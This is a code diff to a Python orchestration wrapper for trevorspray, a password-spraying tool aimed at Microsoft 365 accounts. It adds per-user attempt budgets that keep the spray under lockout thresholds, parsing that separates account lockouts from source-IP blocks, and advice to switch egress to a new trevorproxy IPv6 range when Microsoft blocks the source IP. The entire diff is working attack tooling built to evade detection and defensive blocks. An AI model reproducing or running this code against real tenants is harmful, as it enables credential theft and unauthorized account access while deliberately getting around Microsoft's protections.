@@ -98,9 +98,10 @@ def network_args(cfg: Dict) -> List[str]:
 
 
 def build_spray_command(cfg: Dict, base: List[str], users_file: str, password_file: str) -> List[str]:
+    # -v makes trevorspray log Microsoft's full error text, which is the only way
+    # to tell an account lockout from a blocked source IP (both are AADSTS50053).
     cmd = list(base) + [
-        "-m", "msol", "-u", users_file, "-p", password_file,
-        "--no-loot", "--threads", "1",
+        "-m", "msol", "-u", users_file, "-p", password_file, "--no-loot", "-v", "--threads", "1",
         "--delay", _num(cfg["delay"]), "--timeout", _num(cfg.get("timeout", 10)),
     ]
     if cfg.get("jitter"):
@@ -121,7 +122,13 @@ def estimate_seconds(cfg: Dict, n_users: int, n_passwords: int) -> float:
     per_attempt = cfg["delay"] + cfg.get("jitter", 0) / 2 + 0.5
     per_password = n_users * per_attempt
     groups = -(-n_passwords // max(1, cfg["limit"]))
-    return n_passwords * per_password + max(0, groups - 1) * cfg["wait"] * 60
+    total = n_passwords * per_password + max(0, groups - 1) * cfg["wait"] * 60
+    budget = int(cfg.get("user_budget") or 0)
+    if budget and n_passwords > budget:
+        # Each user gets ``budget`` passwords per budget window.
+        blocks = -(-n_passwords // budget)
+        total = max(total, (blocks - 1) * float(cfg.get("budget_window", 24)) * 3600 + budget * per_password)
+    return total
 
 
 class Campaign:
@@ -276,9 +283,20 @@ class Campaign:
         return None
 
     def pace_guard(self, users: List[str]) -> Optional[str]:
-        """Never exceed ``limit`` attempts per user inside any ``wait`` window,
-        counting attempts from every run against this tenant on this host."""
+        """Never exceed ``limit`` attempts per user inside any ``wait`` window, nor
+        ``user_budget`` attempts inside any ``budget_window``, counting attempts
+        from every run against this tenant on this host."""
         now = self.now()
+        budget = int(self.cfg.get("user_budget") or 0)
+        if budget:
+            window = float(self.cfg.get("budget_window", 24)) * 3600
+            times = [self.ledger.ready_at(u, budget, window, now) for u in users]
+            ready = max(times)
+            if ready > now:
+                blocked = sum(1 for t in times if t > now)
+                return self.wait_until(
+                    ready, f"User budget: {blocked} user(s) already had {budget} attempts in the last "
+                           f"{self.cfg.get('budget_window', 24):g} h (this or another run)")
         ready = max(self.ledger.ready_at(u, self.limit, self.wait_seconds, now) for u in users)
         if ready <= now:
             return None
@@ -419,13 +437,21 @@ class Campaign:
 
         proc = ToolProcess(cmd, self.env)
         state = {"reported": set(), "began": False, "finished": False, "init_failed": "",
-                 "tool_error": "", "web_errors": 0, "stop": None, "count": 0}
+                 "tool_error": "", "web_errors": 0, "stop": None, "count": 0, "locks": []}
 
         def handle(line: str, live: bool) -> None:
             clean = C.strip_ansi(line).strip()
+            p = C.parse_spray_line(line, password, users_set)
             st.log("TOOL " + clean)
             self.ui.raw(clean)
-            p = C.parse_spray_line(line, password, users_set)
+            if p.kind == "lock_detail":
+                state["locks"].append(p.detail)
+                return
+            if p.kind == "result" and p.code == "AADSTS50053":
+                kind = state["locks"].pop(0) if state["locks"] else C.LOCK_UNKNOWN
+                # Defensive: a different kind still queued means we can't be sure which is which.
+                ambiguous = any(k != kind for k in state["locks"])
+                C.refine_lock(p, kind, ambiguous)
             if p.kind == "started":
                 state["began"] = True
             elif p.kind == "finished":
@@ -581,6 +607,18 @@ class Campaign:
                           f"{self.review_streak} unrecognized responses in a row - check review.txt")
         elif outcome == C.UNCERTAIN:
             counters["uncertain"] += 1
+        elif outcome == C.IP_BLOCKED:
+            # Not the account: Microsoft is refusing this source IP.  Keep the user, retry the
+            # pair later, and pause so the operator can change egress.
+            counters["ip_blocked"] = counters.get("ip_blocked", 0) + 1
+            st.append("ip-blocked.txt", f"{user}\tpassword #{idx + 1}\t{fmt_ts(now)}")
+            self.ui.warn(f"IP BLOCKED {user}{code} - Microsoft flagged the source IP; user kept, pair will be retried")
+            self.event("ip_blocked", f"Source IP blocked while spraying {user}", user=user, code=p.code)
+            self.notifier.send("ip_blocked", f"Source IP blocked by Microsoft (AADSTS50053) while spraying {user}")
+            result = ("safety", "ip_blocked",
+                      "Microsoft is blocking sign-ins from this source IP (AADSTS50053, malicious-IP block, "
+                      "not an account lockout). Change egress (e.g. a new trevorproxy IPv6 range) "
+                      "before resuming; the pair will be retried")
         elif outcome == C.THROTTLED:
             counters["throttled"] += 1
             result = ("safety", "throttled", f"Microsoft throttling detected{code}: {p.detail}")
